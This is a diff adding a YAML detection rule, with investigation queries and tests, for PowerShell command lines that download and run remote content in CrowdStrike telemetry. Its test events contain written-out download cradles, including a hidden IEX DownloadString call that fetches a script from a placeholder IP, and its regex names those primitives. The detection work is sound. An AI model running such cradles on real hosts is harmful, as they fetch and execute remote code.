@@ -1,0 +1,91 @@
+id: endpoint.crowdstrike.powershell-download-cradle
+name: PowerShell downloads and runs remote content
+description: >
+  A PowerShell command line combines a download primitive (WebClient, Invoke-WebRequest, BITS) with
+  Invoke-Expression or a remote script or executable URL. This one-line download-and-run pattern is
+  how most commodity loaders and post-exploitation frameworks bring their next stage onto a host
+  without writing a file first.
+severity: high
+status: active
+data_sources: ["crowdstrike:fdr"]
+query: |
+  _type=crowdstrike:fdr event_simpleName=(ProcessRollup2 SyntheticProcessRollup2) event_platform=Win ImageFileName:("powershell.exe" "pwsh.exe")
+  | where match(CommandLine, /downloadstring|downloadfile|downloaddata|invoke-webrequest|invoke-restmethod|\biwr\b|\birm\b|net\.webclient|bitstransfer/i)
+      and match(CommandLine, /\biex\b|invoke-expression|https?:\/\/[^ '"]+\.(exe|dll|ps1|hta|bat|vbs|js)\b/i)
+window: 5m
+every: 1m
+group_by: [aid, UserName]
+dedup: 1h
+tags: [attack.execution, attack.t1059.001, attack.command-and-control, attack.t1105]
+alert:
+  title: "PowerShell download and run by {{ UserName }} on sensor {{ aid }}"
+  fields:
+    - {label: "Sensor ID", value: "{{ aid }}"}
+    - {label: "User", value: "{{ UserName }}"}
+    - {label: "Image", value: "{{ ImageFileName }}"}
+    - {label: "Command line", value: "{{ CommandLine }}"}
+    - {label: "Parent", value: "{{ ParentBaseFileName }}"}
+    - {label: "Sensor address", value: "{{ aip }}"}
+false_positives:
+  - "Bootstrap scripts for package managers and developer tools."
+  - "IT automation that fetches scripts from an internal server."
+investigation:
+  - "The parent and the children of this process: _type=crowdstrike:fdr
+    event_simpleName=(ProcessRollup2 SyntheticProcessRollup2) aid={{ aid }} (TargetProcessId={{
+    ParentProcessId }} or ParentProcessId={{ TargetProcessId }}) | table _time, ImageFileName,
+    CommandLine, ParentBaseFileName, UserName"
+  - "Network connections and DNS lookups from the host: _type=crowdstrike:fdr aid={{ aid }}
+    event_simpleName=(NetworkConnectIP4 NetworkConnectIP6 DnsRequest) | stats count() as events by
+    event_simpleName, RemoteAddressIP4, RemotePort, DomainName | sort -events"
+  - "Other hosts where the same command line ran: _type=crowdstrike:fdr
+    event_simpleName=(ProcessRollup2 SyntheticProcessRollup2) CommandLine=\"{{ CommandLine }}\" |
+    stats count() as runs, values(UserName) as users by aid"
+references:
+  - "https://github.com/CrowdStrike/FDR"
+  - "https://attack.mitre.org/techniques/T1059/001/"
+  - "https://attack.mitre.org/techniques/T1105/"
+author: Trailgrep
+license: Apache-2.0
+tests:
+  - name: "fires on IEX with DownloadString"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "crowdstrike:fdr",
+         "event_simpleName": "ProcessRollup2", "aid": "0a1b2c3d4e5f60718293a4b5c6d7e8f9",
+         "cid": "f9e8d7c6b5a4039281706f5e4d3c2b1a", "aip": "198.51.100.24",
+         "timestamp": "1797761220000", "event_platform": "Win",
+         "ImageFileName": "WindowsPowerShell\\v1.0\\powershell.exe",
+         "CommandLine": "powershell.exe -nop -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.80/a.ps1')\"",
+         "ParentBaseFileName": "cmd.exe", "UserName": "alice", "TargetProcessId": "880123456789",
+         "ParentProcessId": "880123400000",
+         "SHA256HashData": "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08",
+         "UserSid": "S-1-5-21-1111111111-2222222222-3333333333-1105"}
+    expect: {alerts: 1}
+  - name: "fires on Invoke-WebRequest of an executable"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "crowdstrike:fdr",
+         "event_simpleName": "ProcessRollup2", "aid": "0a1b2c3d4e5f60718293a4b5c6d7e8f9",
+         "cid": "f9e8d7c6b5a4039281706f5e4d3c2b1a", "aip": "198.51.100.24",
+         "timestamp": "1797761220000", "event_platform": "Win",
+         "ImageFileName": "WindowsPowerShell\\v1.0\\powershell.exe",
+         "CommandLine": "powershell iwr https://files.example.net/update.exe -OutFile C:\\Users\\Public\\update.exe",
+         "ParentBaseFileName": "explorer.exe", "UserName": "alice",
+         "TargetProcessId": "880123456789", "ParentProcessId": "880123400000",
+         "SHA256HashData": "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08",
+         "UserSid": "S-1-5-21-1111111111-2222222222-3333333333-1105"}
+    expect: {alerts: 1}
+  - name: "quiet for a web request that only reads JSON"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "crowdstrike:fdr",
+         "event_simpleName": "ProcessRollup2", "aid": "0a1b2c3d4e5f60718293a4b5c6d7e8f9",
+         "cid": "f9e8d7c6b5a4039281706f5e4d3c2b1a", "aip": "198.51.100.24",
+         "timestamp": "1797761220000", "event_platform": "Win",
+         "ImageFileName": "WindowsPowerShell\\v1.0\\powershell.exe",
+         "CommandLine": "powershell.exe Invoke-RestMethod https://api.example.com/v1/status",
+         "ParentBaseFileName": "explorer.exe", "UserName": "alice",
+         "TargetProcessId": "880123456789", "ParentProcessId": "880123400000",
+         "SHA256HashData": "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08",
+         "UserSid": "S-1-5-21-1111111111-2222222222-3333333333-1105"}
+    expect: {alerts: 0}
